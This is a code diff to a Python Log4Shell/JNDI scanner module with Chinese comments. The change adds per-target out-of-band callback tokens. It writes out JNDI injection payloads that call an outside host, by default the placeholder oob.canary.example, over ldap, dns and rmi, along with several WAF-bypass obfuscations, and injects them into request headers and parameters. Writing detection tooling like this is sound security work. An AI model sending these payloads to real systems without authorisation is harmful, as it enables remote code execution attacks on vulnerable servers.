@@ -23,20 +23,23 @@ HEADERS = ["User-Agent", "X-Forwarded-For", "X-Api-Version", "Referer",
 PARAMS = ["q", "search", "name", "user", "id", "lang", "keyword", "msg"]
 
 
-def build_payloads(canary: str):
-    """JNDI 标记族：直连 + 常见 WAF/正则绕过写法。"""
+def build_payloads(canary: str, path: str = "wvs"):
+    """JNDI 标记族：直连 + 常见 WAF/正则绕过写法。
+
+    path 为 OOB 唯一 token 时回连可按 token 归属到本目标/模块。
+    """
     c = canary or "oob.canary.example"
     return [
-        f"${{jndi:ldap://{c}/wvs}}",
-        f"${{jndi:dns://{c}/wvs}}",
-        f"${{jndi:rmi://{c}/wvs}}",
+        f"${{jndi:ldap://{c}/{path}}}",
+        f"${{jndi:dns://{c}/{path}}}",
+        f"${{jndi:rmi://{c}/{path}}}",
         # 大小写/嵌套 lookup 绕过
-        f"${{${{lower:j}}ndi:${{lower:l}}dap://{c}/wvs}}",
+        f"${{${{lower:j}}ndi:${{lower:l}}dap://{c}/{path}}}",
         # ${::-x} 空字符串技巧
         ("${${::-j}${::-n}${::-d}${::-i}:${::-l}${::-d}${::-a}${::-p}://"
-         f"{c}/wvs}}"),
+         f"{c}/{path}}}"),
         # env 间接引用
-        f"${{jndi:${{env:WVS_ALG:-ldap}}://{c}/wvs}}",
+        f"${{jndi:${{env:WVS_ALG:-ldap}}://{c}/{path}}}",
     ]
 
 
@@ -47,14 +50,19 @@ class Log4ShellScanner(BaseScanner):
     def run(self):
         # v14: 优先用 OOB 信标（--oob-server / --oob-listen），其次才是 --canary
         oob = getattr(self.ctx, "oob", None)
-        canary = oob.domain if (oob is not None and oob.usable()) else self.config.canary
-        usable = canary_usable(canary) or (oob is not None and oob.usable())
+        oob_ok = oob is not None and oob.usable()
+        # 每目标唯一 token：远程作子域标签，本地作路径段，
+        # 回连只认本 token（路人/其它目标的回连不算数）
+        token = oob.register("log4shell", self.target) if oob_ok else ""
+        canary = oob.callback_host(token) if oob_ok else self.config.canary
+        path = token if (oob_ok and oob.mode == "local") else "wvs"
+        usable = canary_usable(canary) or oob_ok
         if not usable:
             log("WARN", f"canary='{canary}' 属于保留/占位域，回连无法在你本地观测；"
                         "仍照常注入 JNDI 标记（--canary 指向自建 collaborator 或 --oob-server 可直接取证）")
         log("INFO", f"Log4Shell/JNDI 注入（canary={canary}）...")
 
-        payloads = build_payloads(canary)
+        payloads = build_payloads(canary, path=path)
         sent = 0
 
         # 1) 注入请求头
@@ -82,8 +90,8 @@ class Log4ShellScanner(BaseScanner):
 
         # 3) 回连取证：有真实信标时轮询一次
         hits = []
-        if oob is not None and oob.usable():
-            hits = oob.hits(wait=3)
+        if oob_ok:
+            hits = oob.hits(wait=3, token=token)
         if hits:
             first = hits[0]
             self.add("Log4Shell", "CRITICAL",
